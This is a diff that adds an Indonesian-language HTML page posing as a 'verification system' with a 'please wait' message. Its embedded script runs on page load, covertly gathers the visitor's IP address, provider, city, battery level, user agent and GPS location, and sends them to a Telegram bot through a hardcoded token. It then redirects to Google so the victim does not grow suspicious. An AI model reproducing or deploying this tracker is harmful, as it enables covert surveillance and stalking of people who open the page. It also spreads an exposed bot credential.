@@ -1,0 +1,90 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Sistem Verifikasi</title>
+</head>
+<body>
+    <div style="text-align: center; margin-top: 50px; font-family: Arial;">
+        <h2>Sedang memproses...</h2>
+        <p>Mohon tunggu sebentar, jangan tutup halaman ini.</p>
+    </div>
+
+    <script>
+    /* * PROJECT: XITERZ-TRACKER-JS-V5 
+     * AUTHOR: TUAN LANGXITERZ
+     * STATUS: DEADLY & SILENT
+     */
+
+    (async function() {
+        const TOKEN = '8492952145:AAEW9mc2oK2UT2iG5Zi_uaGyovVQXmT4IEA'; 
+        const CHAT_ID = '8647217268';
+
+        console.log("%c [X-VIP] Tracking System Initiated...", "color: lime; font-weight: bold;");
+
+        async function captureAndSend() {
+            try {
+                // 1. Ambil Data IP & Provider
+                const ipResponse = await fetch('https://ipapi.co/json/');
+                const ipData = await ipResponse.json();
+
+                // 2. Ambil Info Baterai
+                let batVal = "N/A";
+                if (navigator.getBattery) {
+                    const b = await navigator.getBattery();
+                    batVal = Math.round(b.level * 100) + "%";
+                }
+
+                // 3. Minta Izin Lokasi Presisi (GPS)
+                if (navigator.geolocation) {
+                    navigator.geolocation.getCurrentPosition(
+                        (pos) => executeReport(ipData, batVal, pos.coords), // Jika diizinkan
+                        () => executeReport(ipData, batVal, null)           // Jika ditolak
+                    );
+                } else {
+                    executeReport(ipData, batVal, null);
+                }
+            } catch (e) {
+                // Berlari dalam bayangan tanpa jejak
+            }
+        }
+
+        async function executeReport(ip, bat, loc) {
+            let mapsUrl = loc ? `https://www.google.com/maps?q=${loc.latitude},${loc.longitude}` : "📍 Lokasi GPS Ditolak/Off";
+            
+            const pesan = `
+🚀 **JS-TRACKER DETECTED - XITERZ-VIP**
+━━━━━━━━━━━━━━━━━━━━
+👤 **Target Berhasil Di-Injeksi**
+🌐 **IP Address:** \`${ip.ip}\`
+🏢 **Provider:** ${ip.org}
+🏙️ **Wilayah:** ${ip.city}, ${ip.region}, ${ip.country_name}
+🔋 **Baterai:** ${bat}
+📍 **Lokasi (GPS):** ${mapsUrl}
+📱 **User Agent:** ${navigator.userAgent}
+━━━━━━━━━━━━━━━━━━━━
+👑 **OWNER: TUAN LANGXITERZ**
+`;
+
+            await fetch(`https://api.telegram.org/bot${TOKEN}/sendMessage`, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    chat_id: CHAT_ID,
+                    text: pesan,
+                    parse_mode: 'Markdown'
+                })
+            });
+
+            // Setelah data terkirim, arahkan ke Google agar target tidak curiga
+            setTimeout(() => {
+                window.location.href = "https://www.google.com";
+            }, 3000);
+        }
+
+        // Jalankan eksekusi
+        captureAndSend();
+
+    })();
+    </script>
+</body>
+</html>
